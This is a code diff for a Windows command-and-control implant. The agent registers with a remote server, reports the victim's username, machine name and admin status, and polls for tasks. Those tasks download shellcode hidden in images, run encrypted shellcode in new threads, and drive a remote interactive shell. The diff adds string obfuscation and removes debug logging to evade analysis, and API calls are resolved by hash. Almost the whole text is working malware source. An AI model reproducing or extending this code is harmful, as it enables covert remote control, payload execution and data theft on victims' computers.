@@ -14,16 +14,8 @@
 #include "crt/Mystring.h"
 #include "crt/vector.h"
 #include "crt/MyWstring.h"
+#include "Utils/obfuscate.h"
 #include <windows.h>
-#include <cstdio>
-
-#define AGENT_DBG(fmt, ...) ((void)0)
-
-static void DumpBufferHexAndAscii(const char* tag, const char* data, usize len) {
-    (void)tag;
-    (void)data;
-    (void)len;
-}
 
 static long long UnixTimeNow() {
     FILETIME ft;
@@ -71,62 +63,45 @@ bool ReportResult(AgentConfig &cfg, const MyString &output);
 static bool TaskHandler(AgentConfig &cfg, const Json &task);
 
 MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
-    AGENT_DBG("RegisterAgent: enter");
-    Json j;
-    j[MyString("action")] = MyString("register");
-    j[MyString("id")]     = cfg.AgentID;
-    j[MyString("ts")]     = UnixTimeNow();
+        Json j;
+    j[MyString(AY_OBFUSCATE("action"))] = MyString(AY_OBFUSCATE("register"));
+    j[MyString(AY_OBFUSCATE("id"))]     = cfg.AgentID;
+    j[MyString(AY_OBFUSCATE("ts"))]     = UnixTimeNow();
 
     info = GetTargetInfo();
 
-    j[MyString("UserName")]        = info.Username;
-    j[MyString("ComputerName")]    = info.ComputerName;
-    j[MyString("IsAdministrator")] = info.IsAdministrator;
-    j[MyString("version")]         = info.WindowsVersion;
+    j[MyString(AY_OBFUSCATE("UserName"))]        = info.Username;
+    j[MyString(AY_OBFUSCATE("ComputerName"))]    = info.ComputerName;
+    j[MyString(AY_OBFUSCATE("IsAdministrator"))] = info.IsAdministrator;
+    j[MyString(AY_OBFUSCATE("version"))]         = info.WindowsVersion;
 
     MyString dump = j.dump();
-    AGENT_DBG("RegisterAgent: json dump len=%llu", (unsigned long long)dump.size());
-    DumpBufferHexAndAscii("RegisterAgent: plain dump", dump.c_str(), dump.size());
-
+        
     MyString encrypted = EncryptBody(dump);
-    AGENT_DBG("RegisterAgent: encrypted len=%llu, empty=%d",
-              (unsigned long long)encrypted.size(), (int)encrypted.empty());
-    DumpBufferHexAndAscii("RegisterAgent: encrypted b64", encrypted.c_str(), encrypted.size());
-
+        
     MyString response  = HttpPost(cfg.HOST, cfg.RegisterEndpoint, encrypted, cfg.PORT, true);
-    AGENT_DBG("RegisterAgent: response len=%llu, empty=%d",
-              (unsigned long long)response.size(), (int)response.empty());
-    DumpBufferHexAndAscii("RegisterAgent: raw response", response.c_str(), response.size());
-
+        
     if (response.empty()) {
-        AGENT_DBG("RegisterAgent: FAIL empty response");
-        return MyString("");
+                return MyString("");
     }
 
     try {
         MyString decrypted = DecryptBody(response);
-        AGENT_DBG("RegisterAgent: decrypted len=%llu, empty=%d",
-                  (unsigned long long)decrypted.size(), (int)decrypted.empty());
-        DumpBufferHexAndAscii("RegisterAgent: decrypted response", decrypted.c_str(), decrypted.size());
-
+                
         Json reply = Json::parse(decrypted);
-        MyString status = reply.value(MyString("status"), MyString(""));
-        AGENT_DBG("RegisterAgent: reply status='%s'", status.c_str() ? status.c_str() : "");
-
-        if (status == MyString("ok")) {
-            MyString id = reply.value(MyString("id"), cfg.AgentID);
+        MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
+        
+        if (status == MyString(AY_OBFUSCATE("ok"))) {
+            MyString id = reply.value(MyString(AY_OBFUSCATE("id")), cfg.AgentID);
             if (!id.empty()) {
                 cfg.AgentID = id;
-                AGENT_DBG("RegisterAgent: OK id='%s'", id.c_str() ? id.c_str() : "");
-                return id;
+                                return id;
             }
         }
     } catch (...) {
-        AGENT_DBG("RegisterAgent: EXCEPTION in decrypt/parse");
-    }
+            }
 
-    AGENT_DBG("RegisterAgent: FAIL");
-    return MyString("");
+        return MyString("");
 }
 
 static bool TaskHandler(AgentConfig &cfg, const Json &task) {
@@ -138,16 +113,16 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
 
 
-    if (task.contains(MyString("stage_url"))) {
-        const Json& su = task[MyString("stage_url")];
+    if (task.contains(MyString(AY_OBFUSCATE("stage_url")))) {
+        const Json& su = task[MyString(AY_OBFUSCATE("stage_url"))];
         if (!su.is_object()) {
-            ReportResult(cfg, MyString("stage_url: invalid format"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("stage_url: invalid format")));
             return false;
         }
 
-        MyString url = su.value(MyString("url"), MyString(""));
+        MyString url = su.value(MyString(AY_OBFUSCATE("url")), MyString(""));
         if (url.empty()) {
-            ReportResult(cfg, MyString("stage_url: empty"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("stage_url: empty")));
             return false;
         }
 
@@ -158,13 +133,13 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 
         ImageInfo img = GetImage(wurl);
         if (img.ImageBlob.empty()) {
-            ReportResult(cfg, MyString("stage_url: download failed"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("stage_url: download failed")));
             return false;
         }
 
         ImageInfo sc = ExtractShellCode(img.ImageBlob);
         if (sc.shellcode.empty()) {
-            ReportResult(cfg, MyString("stage_url: no shellcode in image"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("stage_url: no shellcode in image")));
             return false;
         }
 
@@ -175,34 +150,34 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         HANDLE h1 = MyCreateThread(nullptr, 0, PayloadThread, tcfg1, 0, nullptr);
         if(!h1){
             delete tcfg1;
-            ReportResult(cfg, MyString("CreateThread failed"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("CreateThread failed")));
             return false;
         }
         MyCloseHandle(h1);
-        ReportResult(cfg, MyString("stage_url: injected"));
+        ReportResult(cfg, MyString(AY_OBFUSCATE("stage_url: injected")));
         return true;
     }
 
-    if (task.contains(MyString("shellcode"))) {
-        const Json& sc = task[MyString("shellcode")];
+    if (task.contains(MyString(AY_OBFUSCATE("shellcode")))) {
+        const Json& sc = task[MyString(AY_OBFUSCATE("shellcode"))];
         if (!sc.is_object()) {
-            ReportResult(cfg, MyString("shellcode: invalid format"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("shellcode: invalid format")));
             return false;
         }
 
-        MyString key_b64  = sc.value(MyString("key"),  MyString(""));
-        MyString iv_b64   = sc.value(MyString("iv"),   MyString(""));
-        MyString blob_b64 = sc.value(MyString("blob"), MyString(""));
+        MyString key_b64  = sc.value(MyString(AY_OBFUSCATE("key")),  MyString(""));
+        MyString iv_b64   = sc.value(MyString(AY_OBFUSCATE("iv")),   MyString(""));
+        MyString blob_b64 = sc.value(MyString(AY_OBFUSCATE("blob")), MyString(""));
 
         if (key_b64.empty() || iv_b64.empty() || blob_b64.empty()) {
-            ReportResult(cfg, MyString("shellcode: missing fields"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("shellcode: missing fields")));
             return false;
         }
 
         Vector<BYTE> shellcode = decryptShellCode(key_b64, iv_b64, blob_b64);
 
         if (shellcode.empty()) {
-            ReportResult(cfg, MyString("shellcode empty"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("shellcode empty")));
             return false;
         }
  
@@ -213,50 +188,50 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         HANDLE h = MyCreateThread(nullptr, 0, PayloadThread, tcfg, 0, nullptr);
         if(!h){
             delete tcfg;
-            ReportResult(cfg, MyString("CreateThread failed"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("CreateThread failed")));
             return false;
         }
         MyCloseHandle(h);
-        ReportResult(cfg, MyString("shellcode completed"));
+        ReportResult(cfg, MyString(AY_OBFUSCATE("shellcode completed")));
         return true;
     }
 
-     if (task.contains(MyString("shell"))) {
-        const Json& sh = task[MyString("shell")];
-        MyString action = sh.value(MyString("action"), MyString(""));
-        MyString data   = sh.value(MyString("data"),   MyString(""));
+     if (task.contains(MyString(AY_OBFUSCATE("shell")))) {
+        const Json& sh = task[MyString(AY_OBFUSCATE("shell"))];
+        MyString action = sh.value(MyString(AY_OBFUSCATE("action")), MyString(""));
+        MyString data   = sh.value(MyString(AY_OBFUSCATE("data")),   MyString(""));
 
-        if (action == MyString("start")) {
-            ReportResult(cfg, ShellStart() ? MyString("shell started")
-                                           : MyString("shell start failed"));
+        if (action == MyString(AY_OBFUSCATE("start"))) {
+            ReportResult(cfg, ShellStart() ? MyString(AY_OBFUSCATE("shell started"))
+                                           : MyString(AY_OBFUSCATE("shell start failed")));
             return true;
         }
-        if (action == MyString("exec")) {
+        if (action == MyString(AY_OBFUSCATE("exec"))) {
             // авто-старт, если шелл ещё не запущен
             if (!ShellIsRunning() && !ShellStart()) {
-                ReportResult(cfg, MyString("shell start failed"));
+                ReportResult(cfg, MyString(AY_OBFUSCATE("shell start failed")));
                 return true;
             }
             // команда + Enter. Вывод стримится через быстрый полл в BeaconLoop.
             MyString full = data;
             full.append("\r\n");
             if (!ShellWrite(full.c_str(), full.size())) {
-                ReportResult(cfg, MyString("shell not running"));
+                ReportResult(cfg, MyString(AY_OBFUSCATE("shell not running")));
             }
             return true;
         }
-        if (action == MyString("read")) {
+        if (action == MyString(AY_OBFUSCATE("read"))) {
             MyString out;
             ShellRead(out);
             ReportResult(cfg, out);
             return true;
         }
-        if (action == MyString("stop")) {
+        if (action == MyString(AY_OBFUSCATE("stop"))) {
             ShellStop();
-            ReportResult(cfg, MyString("shell stopped"));
+            ReportResult(cfg, MyString(AY_OBFUSCATE("shell stopped")));
             return true;
         }
-        ReportResult(cfg, MyString("shell: unknown action"));
+        ReportResult(cfg, MyString(AY_OBFUSCATE("shell: unknown action")));
         return true;
     }
 
@@ -264,131 +239,92 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 }
 
 bool sendBeacon(AgentConfig &cfg) {
-    AGENT_DBG("sendBeacon: enter");
-    Json j;
-    j[MyString("action")] = MyString("beacon");
-    j[MyString("id")]     = cfg.AgentID;
-    j[MyString("ts")]     = UnixTimeNow();
+        Json j;
+    j[MyString(AY_OBFUSCATE("action"))] = MyString(AY_OBFUSCATE("beacon"));
+    j[MyString(AY_OBFUSCATE("id"))]     = cfg.AgentID;
+    j[MyString(AY_OBFUSCATE("ts"))]     = UnixTimeNow();
 
     MyString dump = j.dump();
-    AGENT_DBG("sendBeacon: json dump len=%llu", (unsigned long long)dump.size());
-    DumpBufferHexAndAscii("sendBeacon: plain dump", dump.c_str(), dump.size());
-
+        
     MyString encrypted = EncryptBody(dump);
-    AGENT_DBG("sendBeacon: encrypted len=%llu, empty=%d",
-              (unsigned long long)encrypted.size(), (int)encrypted.empty());
-    DumpBufferHexAndAscii("sendBeacon: encrypted b64", encrypted.c_str(), encrypted.size());
-
+        
     MyString response  = HttpPost(cfg.HOST, cfg.BeaconLoopEndpoint, encrypted, cfg.PORT, true);
-    AGENT_DBG("sendBeacon: response len=%llu, empty=%d",
-              (unsigned long long)response.size(), (int)response.empty());
-    DumpBufferHexAndAscii("sendBeacon: raw response", response.c_str(), response.size());
-
+        
     if (response.empty()) {
-        AGENT_DBG("sendBeacon: FAIL empty response");
-        return false;
+                return false;
     }
 
     MyString decrypted;
     try {
         decrypted = DecryptBody(response);
     } catch (...) {
-        AGENT_DBG("sendBeacon: EXCEPTION in DecryptBody");
-        return false;
+                return false;
     }
-    AGENT_DBG("sendBeacon: decrypted len=%llu, empty=%d",
-              (unsigned long long)decrypted.size(), (int)decrypted.empty());
-    DumpBufferHexAndAscii("sendBeacon: decrypted response", decrypted.c_str(), decrypted.size());
-
+        
     if (decrypted.empty()) {
-        AGENT_DBG("sendBeacon: FAIL empty decrypted");
-        return false;
+                return false;
     }
 
     try {
         Json reply = Json::parse(decrypted);
-        MyString status = reply.value(MyString("status"), MyString(""));
-        AGENT_DBG("sendBeacon: reply status='%s'", status.c_str() ? status.c_str() : "");
-
-        if (reply.value(MyString("status"), MyString("")) == MyString("unknown")) {
-            AGENT_DBG("sendBeacon: FAIL status unknown");
-            return false;
+        MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
+        
+        if (reply.value(MyString(AY_OBFUSCATE("status")), MyString("")) == MyString(AY_OBFUSCATE("unknown"))) {
+                        return false;
         }
 
-        if (reply.contains(MyString("tasks"))) {
-            const Json& tasks = reply[MyString("tasks")];
+        if (reply.contains(MyString(AY_OBFUSCATE("tasks")))) {
+            const Json& tasks = reply[MyString(AY_OBFUSCATE("tasks"))];
             if (tasks.is_array()) {
-                AGENT_DBG("sendBeacon: tasks count=%llu", (unsigned long long)tasks.elements.size());
-                for (usize i = 0; i < tasks.elements.size(); ++i) {
+                                for (usize i = 0; i < tasks.elements.size(); ++i) {
                     TaskHandler(cfg, tasks.elements[i]);
                 }
             }
         }
 
-        AGENT_DBG("sendBeacon: OK");
-        return true;
+                return true;
     } catch (...) {
-        AGENT_DBG("sendBeacon: EXCEPTION in Json::parse");
-        return false;
+                return false;
     }
 }
 
 bool ReportResult(AgentConfig &cfg, const MyString &output) {
-    AGENT_DBG("ReportResult: enter output_len=%llu", (unsigned long long)output.size());
-    Json j;
-    j[MyString("action")] = MyString("result");
-    j[MyString("id")]     = cfg.AgentID;
-    j[MyString("ts")]     = UnixTimeNow();
-    j[MyString("output")] = output;
+        Json j;
+    j[MyString(AY_OBFUSCATE("action"))] = MyString(AY_OBFUSCATE("result"));
+    j[MyString(AY_OBFUSCATE("id"))]     = cfg.AgentID;
+    j[MyString(AY_OBFUSCATE("ts"))]     = UnixTimeNow();
+    j[MyString(AY_OBFUSCATE("output"))] = output;
 
     MyString encrypted;
     try {
         MyString dump = j.dump();
-        AGENT_DBG("ReportResult: json dump len=%llu", (unsigned long long)dump.size());
-        DumpBufferHexAndAscii("ReportResult: plain dump", dump.c_str(), dump.size());
-        encrypted = EncryptBody(dump);
+                        encrypted = EncryptBody(dump);
     } catch (...) {
-        AGENT_DBG("ReportResult: EXCEPTION in EncryptBody");
-        return false;
+                return false;
     }
-    AGENT_DBG("ReportResult: encrypted len=%llu, empty=%d",
-              (unsigned long long)encrypted.size(), (int)encrypted.empty());
-    DumpBufferHexAndAscii("ReportResult: encrypted b64", encrypted.c_str(), encrypted.size());
-
+        
     MyString response = HttpPost(cfg.HOST, cfg.ResultEndpoint, encrypted, cfg.PORT, true);
-    AGENT_DBG("ReportResult: response len=%llu, empty=%d",
-              (unsigned long long)response.size(), (int)response.empty());
-    DumpBufferHexAndAscii("ReportResult: raw response", response.c_str(), response.size());
-    if (response.empty()) {
-        AGENT_DBG("ReportResult: FAIL empty response");
-        return false;
+            if (response.empty()) {
+                return false;
     }
 
     MyString decrypted;
     try {
         decrypted = DecryptBody(response);
     } catch (...) {
-        AGENT_DBG("ReportResult: EXCEPTION in DecryptBody");
-        return false;
+                return false;
     }
-    AGENT_DBG("ReportResult: decrypted len=%llu, empty=%d",
-              (unsigned long long)decrypted.size(), (int)decrypted.empty());
-    DumpBufferHexAndAscii("ReportResult: decrypted response", decrypted.c_str(), decrypted.size());
-
+        
     try {
         Json reply = Json::parse(decrypted);
-        MyString status = reply.value(MyString("status"), MyString(""));
-        AGENT_DBG("ReportResult: reply status='%s'", status.c_str() ? status.c_str() : "");
-        if (reply.value(MyString("status"), MyString("")) == MyString("ok")) {
-            AGENT_DBG("ReportResult: OK");
-            return true;
+        MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
+                if (reply.value(MyString(AY_OBFUSCATE("status")), MyString("")) == MyString(AY_OBFUSCATE("ok"))) {
+                        return true;
         }
     } catch (...) {
-        AGENT_DBG("ReportResult: EXCEPTION in Json::parse");
-    }
+            }
 
-    AGENT_DBG("ReportResult: FAIL");
-    return false;
+        return false;
 }
 
 void BeaconLoop(AgentConfig &cfg) {
